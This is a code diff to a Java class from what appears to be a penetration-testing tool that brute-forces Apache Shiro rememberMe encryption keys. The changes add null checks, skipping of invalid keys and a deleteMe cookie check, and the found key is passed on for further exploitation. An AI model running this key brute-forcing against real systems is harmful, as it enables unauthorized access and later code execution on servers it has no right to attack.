@@ -81,11 +81,13 @@ public class BruteKey {
         boolean tryCBC = "爆破所有".equals(cryptType) || "CBC".equals(cryptType);
         boolean tryGCM = "爆破所有".equals(cryptType) || "GCM".equals(cryptType);
 
-        // 获取请求方式（从 UI 获取，默认 GET）
-        String requestType = globalComponents.requestTypeComboBox != null ? globalComponents.requestTypeComboBox.getValue() : "GET";
-        // 获取 Content-Type 和请求体
-        String contentType = globalComponents.contentTypeField != null ? globalComponents.contentTypeField.getValue() : null;
-        String requestBody = globalComponents.requestBodyField != null ? globalComponents.requestBodyField.getText().trim() : null;
+        // 优先使用 TargetOBJ 中的配置（由 UI 线程预先填充），避免后台线程读取 JavaFX 控件
+        String requestType = url.getRequestType() != null ? url.getRequestType()
+                : (globalComponents.requestTypeComboBox != null ? globalComponents.requestTypeComboBox.getValue() : "GET");
+        String contentType = url.getContentType() != null ? url.getContentType()
+                : (globalComponents.contentTypeField != null ? globalComponents.contentTypeField.getValue() : null);
+        String requestBody = url.getRequestBody() != null ? url.getRequestBody()
+                : (globalComponents.requestBodyField != null ? globalComponents.requestBodyField.getText().trim() : null);
 
         // 【优化】在循环前先发送一次 rememberMe=123 请求，检测是否存在 Shiro 框架
         // 创建请求体（根据用户配置）
@@ -94,6 +96,17 @@ public class BruteKey {
         Map<String, String> headers_123 = new HashMap<>();
         headers_123.put("Cookie", rememberMeString + "=" + "123");
         ResponseOBJ response_123 = HttpRequest.httpRequest(url, httpRequestBody, headers_123, requestType);
+
+        // 请求失败（网络异常、超时、连接拒绝等）时 response_123 为 null，需提前返回避免空指针
+        if (response_123 == null || response_123.getHeaders() == null) {
+            System.out.println(Log.buffer_logging("EROR", "请求目标失败，请检查网络、目标地址或代理配置"));
+            if (globalComponents.logArea != null) {
+                Platform.runLater(() -> {
+                    appendLogWithScroll(globalComponents.logArea, "[EROR]请求目标失败，请检查网络、目标地址或代理配置\n");
+                });
+            }
+            return keyInfoObj;
+        }
 
         // 先判断是否存在shiro框架
         // 检查所有 Set-Cookie 头中是否包含 rememberMe 关键字
@@ -130,7 +143,7 @@ public class BruteKey {
         for (String s : keys) {
 
             // 检查是否需要停止
-            if (globalComponents.stopFlag) {
+            if (globalComponents.stopFlag != null && globalComponents.stopFlag.get()) {
                 Platform.runLater(() -> {
                     appendLogWithScroll(globalComponents.logArea, "[INFO]检测已停止\n");
                 });
@@ -152,11 +165,21 @@ public class BruteKey {
             String payload_cbc = null;
             String payload_gcm = null;
 
-            if (tryCBC) {
-                payload_cbc = rememberMeString + "=" + Tools.CBC_Encrypt(s, checkData);
-            }
-            if (tryGCM) {
-                payload_gcm = rememberMeString + "=" + Tools.GCM_Encrypt(s, checkData);
+            try {
+                if (tryCBC) {
+                    payload_cbc = rememberMeString + "=" + Tools.CBC_Encrypt(s, checkData);
+                }
+                if (tryGCM) {
+                    payload_gcm = rememberMeString + "=" + Tools.GCM_Encrypt(s, checkData);
+                }
+            } catch (IllegalArgumentException e) {
+                // 字典中存在非法 Base64 密钥，跳过而不是中断整个爆破流程
+                System.out.println(Log.buffer_logging("WARN", "跳过无效 key: " + s));
+                continue;
+            } catch (Exception e) {
+                // 其他密钥格式异常（如 AES 密钥长度不合法），同样跳过
+                System.out.println(Log.buffer_logging("WARN", "跳过无效 key: " + s + " (" + e.getMessage() + ")"));
+                continue;
             }
 
             // 构造 CBC 和 GCM 请求（不需要重复发送 rememberMe=123）
@@ -193,17 +216,19 @@ public class BruteKey {
             boolean gcmSuccess = false;
 
             // 检查 CBC 模式
-            if (tryCBC && response_cbc != null) {
+            if (tryCBC && response_cbc != null && response_cbc.getHeaders() != null) {
                 int length_cbc = response_cbc.getHeaders().size();
-                if (length_cbc != length_123 && response_cbc.getStatusCode() != 400 && response_cbc.getHeaders().get("Set-Cookie") == null) {
+                if (length_cbc != length_123 && response_cbc.getStatusCode() != 400
+                        && !containsRememberMeDeleteMe(response_cbc.getHeaders().values("Set-Cookie"), rememberMeString)) {
                     cbcSuccess = true;
                 }
             }
 
             // 检查 GCM 模式
-            if (tryGCM && response_gcm != null) {
+            if (tryGCM && response_gcm != null && response_gcm.getHeaders() != null) {
                 int length_gcm = response_gcm.getHeaders().size();
-                if (length_gcm != length_123 && response_gcm.getStatusCode() != 400 && response_gcm.getHeaders().get("Set-Cookie") == null) {
+                if (length_gcm != length_123 && response_gcm.getStatusCode() != 400
+                        && !containsRememberMeDeleteMe(response_gcm.getHeaders().values("Set-Cookie"), rememberMeString)) {
                     gcmSuccess = true;
                 }
             }
@@ -219,7 +244,24 @@ public class BruteKey {
         }
 
         // 获取请求参数（requestType、contentType、requestBody 已在方法开头定义）
-        String cookie = globalComponents.cookieField != null ? globalComponents.cookieField.getText() : null;
+        String cookie = null;
+        if (url.getHeaders() != null) {
+            cookie = url.getHeaders().get("Cookie");
+        }
+        if (cookie == null && globalComponents.cookieField != null) {
+            cookie = globalComponents.cookieField.getText();
+        }
+
+        // 未找到 key 时不应继续同步空配置
+        if (keyInfoObj.getKey() == null) {
+            System.out.println(Log.buffer_logging("FAIL", "未发现有效 key"));
+            if (globalComponents.logArea != null) {
+                Platform.runLater(() -> {
+                    appendLogWithScroll(globalComponents.logArea, "[FAIL]未发现有效 key\n");
+                });
+            }
+            return keyInfoObj;
+        }
 
         // 处理前端显示
         if (globalComponents.logArea != null) {
@@ -242,6 +284,18 @@ public class BruteKey {
         FindClassByBombTab.updateFromShiro550Static(url.getUrl(), keyInfoObj.getKey(), rememberMeString, keyInfoObj.getType(), requestType, cookie, contentType, requestBody);
 
         return keyInfoObj;
+    }
+
+    /**
+     * 判断 Set-Cookie 中是否包含指定 rememberMe 字段的 deleteMe 标记
+     */
+    private static boolean containsRememberMeDeleteMe(java.util.List<String> setCookies, String rememberMeString) {
+        for (String setCookie : setCookies) {
+            if (setCookie.contains(rememberMeString + "=deleteMe")) {
+                return true;
+            }
+        }
+        return false;
     }
 
     /**
